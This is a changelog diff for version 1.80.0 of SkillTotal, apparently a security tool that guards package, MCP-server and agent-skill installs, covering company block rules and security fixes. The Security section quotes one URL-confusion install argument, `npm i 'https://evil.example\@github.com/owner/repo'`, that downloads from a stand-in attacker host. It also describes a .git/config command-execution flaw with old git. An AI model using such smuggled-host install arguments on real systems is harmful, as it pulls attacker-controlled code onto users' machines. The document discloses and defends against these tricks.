@@ -4,16 +4,63 @@ All notable changes to the SkillTotal engine. Format loosely follows
 [Keep a Changelog](https://keepachangelog.com); the project uses
 [SemVer](https://semver.org). See `RULES_CHANGELOG.md` for detection-rule changes.
 
-## [Unreleased]
+## [1.80.0]
+
+### Added
+- A machine that joined a company with `machine join` now follows the company's rules in the install hooks,
+  `guard` and `guard --installed`. A blocked npm or PyPI package named in the command, or a remote MCP
+  server on a blocked host, is refused with the company's reason. `guard --installed` also compares
+  plugins, skills and editor extensions. An allowed release is not asked about for its risk, but
+  malicious indicators still stop it.
+- The rules are fetched from the server the machine joined, and the request says nothing about the
+  install. `machine join` fetches them and says whether it got them. The install hooks and `guard` ask
+  again when the stored list is over a minute old, and `inventory --send` every time. If the server cannot
+  be reached, the last stored list applies and the command says how old it is. With no stored list, the
+  company blocks nothing.
+- `skilltotal machine refresh` fetches the company's rules now and says whether this machine has them.
+- `guard <folder>` applies the company's decision when the folder is that of an installed plugin, skill or
+  editor extension. The rest of its check is unchanged. When it allows a source that it cannot compare with
+  the company's blocks, such as any other folder or a git address, it says so.
+- The report of `inventory --send` names the number of the list of rules stored on the machine
+  (`rules_number`), so the company can see which computers do not have its newest decisions yet.
+- A company's block is a guard against mistakes and can be bypassed. Git sources, local files
+  (except the folder of an installed component given to `guard`), lockfiles, requirements files and the
+  dependencies of a package are not compared. An MCP server that
+  connects through `mcp-remote` or a similar program may be compared only later, by `guard --installed`,
+  or never when it is added to Codex. See [what a block compares](docs/installed-components.md#what-a-block-compares).
+- `skilltotal machine request` asks the company to allow one exact npm or PyPI release.
 
 ### Security
-- With a git released before May 2024 (older than 2.45 and without that month's security update, such
-  as 2.39.4 or 2.43.4), `scan --staged` could run a command named in the scanned repository's own
-  `.git/config`: git used it to fetch a staged object the repository lacked. With such a git,
-  `scan --staged` now refuses a partial clone, and a repository whose own config includes other
-  files: it exits with 1 and asks you to update git to 2.45.1 or later. With a newer git nothing
-  changes. `git clone` does not copy `.git/config`, so this needed a folder that came with its
-  `.git` inside, such as an unpacked archive.
+- The install hook could name a different host than the one an install contacts. For
+  `npm i 'https://evil.example\@github.com/owner/repo'` it said it had checked the GitHub repository,
+  while npm downloads from `evil.example`. The hook now asks about an address that programs can read
+  differently, and shows it as written (a password or secret query value it recognizes is still
+  replaced by `…`).
+- `npm i name@owner/repo` and `npm i name@<address>` install from that repository or address, but the hook
+  checked the registry package `name`. It now asks. It also asks about an argument it cannot read,
+  which it used to skip.
+- With an old git, `scan --staged` could run a command named in the scanned repository's own
+  `.git/config`: git used it to fetch a staged object the repository lacked. This concerns git 2.45.0 and
+  older releases without the May 2024 security updates (2.39.4, 2.40.2, 2.41.1, 2.42.2, 2.43.4 and 2.44.1
+  have them). With such a git, `scan --staged` now refuses a partial clone and a repository whose own
+  config includes other files. It exits with 1 and asks you to update git to 2.45.1 or later. Every
+  other repository is scanned as before, and an `include` in your personal git config changes nothing.
+  Some distributions add security fixes without changing git's version number (Ubuntu 24.04 has git
+  2.43.0); such a git is treated as old. `git clone` does not copy `.git/config`, so the attack needed a folder that came with its `.git`
+  inside, such as an unpacked archive.
+- A secret value at the very end of an address was still shown when git repeated the address with a
+  slash after it (`?token=SECRET/`). It is now overwritten there too, and the slash stays.
+
+### Changed
+- `machine leave` also deletes the stored company rules.
+
+### Fixed
+- Detection: a sentence in `AGENTS.md`, `CLAUDE.md` or a skill that only mentions a folder is no longer
+  read as an order to read its files. Sample prompts in such a folder made a popular package read as
+  malicious. An order that follows a further negation now counts where it was missed (ruleset 172).
+- When the company's server cannot be reached, the message says why in plain words instead of a system
+  error such as `[WinError 10061]`. A refused connection to a registry is now recognized on Windows in any
+  language.
 
 ## [1.79.0]
 
